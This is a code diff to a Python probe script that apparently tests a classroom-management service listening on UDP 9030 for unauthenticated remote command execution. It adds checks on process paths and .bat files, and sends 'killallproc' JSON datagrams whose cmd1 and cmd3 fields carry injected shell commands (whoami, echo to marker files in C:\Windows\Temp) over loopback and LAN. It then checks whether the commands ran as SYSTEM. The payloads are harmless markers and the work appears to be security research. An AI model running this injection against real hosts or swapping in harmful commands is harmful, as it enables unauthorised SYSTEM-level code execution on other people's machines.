@@ -37,7 +37,8 @@ INJECT = "--inject" in sys.argv
 
 INTEREST = [5039, 5099, 9030, 9002, 9004, 8045, 9003, 9005]
 
-MARKER_NAMES = ["oe_inject_marker.txt", "oe_killproc.txt", "oe_whoami.txt"]
+MARKER_NAMES = ["oe_inject_marker.txt", "oe_killproc.txt", "oe_whoami.txt",
+                "oe_cmd1only.txt"]
 
 OE_PROC_HINTS = (
     "student.exe", "studentlogic.dll", "teacher.exe", "multiclient.exe",
@@ -442,6 +443,101 @@ def udp_send_json(host, port, obj, timeout=2.0):
     return res
 
 
+# --------------------------------------------------------------------------- #
+# .bat artifact forensics: where does killallproc write kill1/kill3.bat?
+# --------------------------------------------------------------------------- #
+BAT_NAMES = ["kill3.bat", "kill1.bat"]
+SYSTEM_DIRS = [
+    os.path.join("C:" + os.sep, "Windows", "System32"),
+    os.path.join("C:" + os.sep, "Windows"),
+    os.path.join("C:" + os.sep, "Windows", "Temp"),
+    os.path.join("C:" + os.sep, "ProgramData"),
+    "C:" + os.sep,
+]
+
+
+def process_image_paths():
+    """pid -> full image path for every process we can query."""
+    kernel32 = ctypes.WinDLL("kernel32", use_last_error=True)
+    psapi = ctypes.WinDLL("psapi", use_last_error=True)
+    kernel32.OpenProcess.restype = wintypes.HANDLE
+    kernel32.OpenProcess.argtypes = [wintypes.DWORD, wintypes.BOOL, wintypes.DWORD]
+    kernel32.CloseHandle.argtypes = [wintypes.HANDLE]
+    kernel32.QueryFullProcessImageNameW.restype = wintypes.BOOL
+    kernel32.QueryFullProcessImageNameW.argtypes = [
+        wintypes.HANDLE, wintypes.DWORD, wintypes.LPWSTR,
+        ctypes.POINTER(wintypes.DWORD)]
+    psapi.EnumProcesses.restype = wintypes.BOOL
+    psapi.EnumProcesses.argtypes = [ctypes.POINTER(wintypes.DWORD),
+                                    wintypes.DWORD,
+                                    ctypes.POINTER(wintypes.DWORD)]
+    buf = (wintypes.DWORD * 4096)()
+    need = wintypes.DWORD(0)
+    if not psapi.EnumProcesses(buf, ctypes.sizeof(buf), ctypes.byref(need)):
+        return {}
+    count = need.value // ctypes.sizeof(wintypes.DWORD)
+    out = {}
+    for i in range(count):
+        pid = int(buf[i])
+        if pid == 0:
+            continue
+        h = kernel32.OpenProcess(0x1000, False, pid)   # QUERY_LIMITED_INFORMATION
+        if not h:
+            continue
+        try:
+            path_buf = ctypes.create_unicode_buffer(1024)
+            size = wintypes.DWORD(1024)
+            if kernel32.QueryFullProcessImageNameW(h, 0, path_buf,
+                                                   ctypes.byref(size)):
+                out[pid] = path_buf.value
+        finally:
+            kernel32.CloseHandle(h)
+    return out
+
+
+def candidate_dirs(images=None):
+    dirs = list(SYSTEM_DIRS)
+    for path in (images or {}).values():
+        try:
+            d = os.path.dirname(path)
+            if d:
+                dirs.append(d)
+        except Exception:
+            pass
+    seen, out = set(), []
+    for d in dirs:
+        key = d.rstrip("\\").lower()
+        if key and key not in seen:
+            seen.add(key)
+            out.append(d)
+    return out
+
+
+def scan_bats(dirs):
+    """Snapshot kill1.bat / kill3.bat in every candidate directory."""
+    found = {}
+    for d in dirs:
+        for name in BAT_NAMES:
+            cand = os.path.join(d, name)
+            try:
+                st = os.stat(cand)
+            except OSError:
+                continue
+            preview = ""
+            try:
+                with open(cand, "r", encoding="utf-8", errors="replace") as fh:
+                    preview = fh.read(400)
+            except OSError as exc:
+                preview = "<read error: %s>" % exc
+            found[cand] = {
+                "size": st.st_size,
+                "mtime": time.strftime("%Y-%m-%dT%H:%M:%S", time.gmtime(st.st_mtime)),
+                "preview": preview,
+            }
+    return found
+
+
+
 def probe_mmpc_udp(host, port=9030):
     """MMPC binds UDP 9030 on the wildcard address and dispatches JSON
     datagrams by their "type" field without any sender authentication.
@@ -473,16 +569,37 @@ def probe_mmpc_udp(host, port=9030):
         ' & whoami> C:\\Windows\\Temp\\oe_whoami.txt'
         ' & echo %USERNAME%/%USERDOMAIN%>> C:\\Windows\\Temp\\oe_whoami.txt'
     )
-    for label, obj in (
+    images = process_image_paths()
+    dirs = candidate_dirs(images)
+    out["candidate_dirs"] = dirs
+    out["mmpc_image"] = images.get(
+        next((pid for pid, nm in process_map().items()
+              if nm.lower() == "mmpc.exe"), -1), "")
+    try:
+        _wv = sys.getwindowsversion()
+        out["windows_version"] = {
+            "major": _wv.major, "minor": _wv.minor, "build": _wv.build,
+            "platform": _wv.platform, "service_pack": _wv.service_pack,
+        }
+    except Exception as exc:                      # noqa: BLE001
+        out["windows_version"] = {"error": str(exc)}
+    out["bats_before"] = scan_bats(dirs)
+
+    probes = [
         ("killallproc cmd3", {"type": "killallproc", "cmd3": probe_cmd3}),
+        ("killallproc cmd1only",
+         {"type": "killallproc",
+          "cmd1": "echo ONLY_CMD1> C:\\Windows\\Temp\\oe_cmd1only.txt"}),
         ("killallproc cmd1+cmd3",
          {"type": "killallproc", "cmd3": probe_cmd3, "cmd1": probe_cmd3}),
-    ):
+    ]
+    for label, obj in probes:
         before = snapshot_procs()
         res = udp_send_json(host, port, obj)
         time.sleep(2.0)
         res["new_procs"] = new_procs(before, snapshot_procs())
         res["markers_after"] = find_markers()
+        res["bats_after"] = scan_bats(dirs)
         res["label"] = label
         out["attempts"].append(res)
         log("mmpc-udp[%s] reply=%r new=%s markers=%s" % (
@@ -877,6 +994,13 @@ def main():
         a("--- MMPC UDP 9030 probe (SYSTEM service, design = local IPC bus) ---")
         a("    bind=%s addrs=%s owners=%s" % (
             mp.get("bind"), mp.get("addrs"), mp.get("owners")))
+        a("    windows_version=%s" % (mp.get("windows_version"),))
+        a("    mmpc_image=%s" % (mp.get("mmpc_image"),))
+        a("    candidate_dirs=%s" % (mp.get("candidate_dirs"),))
+        if mp.get("bats_before"):
+            a("    bats_before: %s" % sorted(mp["bats_before"]))
+        else:
+            a("    bats_before: (none)")
         for via_key in ("via_loopback", "via_lan"):
             blk = mp.get(via_key)
             if not blk:
@@ -886,6 +1010,11 @@ def main():
                 a("        %-20s sent=%r" % (at["label"], at["sent"]))
                 a("            reply_state=%s reply=%r new_procs=%s" % (
                     at.get("reply_state"), at.get("reply"), at.get("new_procs")))
+                if at.get("bats_after") is not None:
+                    a("            BATS AFTER: %s" % sorted(at["bats_after"]))
+                    for _p, _m in sorted(at["bats_after"].items()):
+                        a("                %s size=%s mtime=%s preview=%r" % (
+                            _p, _m["size"], _m["mtime"], _m["preview"][:160]))
                 if at.get("markers_after"):
                     a("            MARKERS: %s" % [
                         (m["path"], m["content"].strip()[:120])
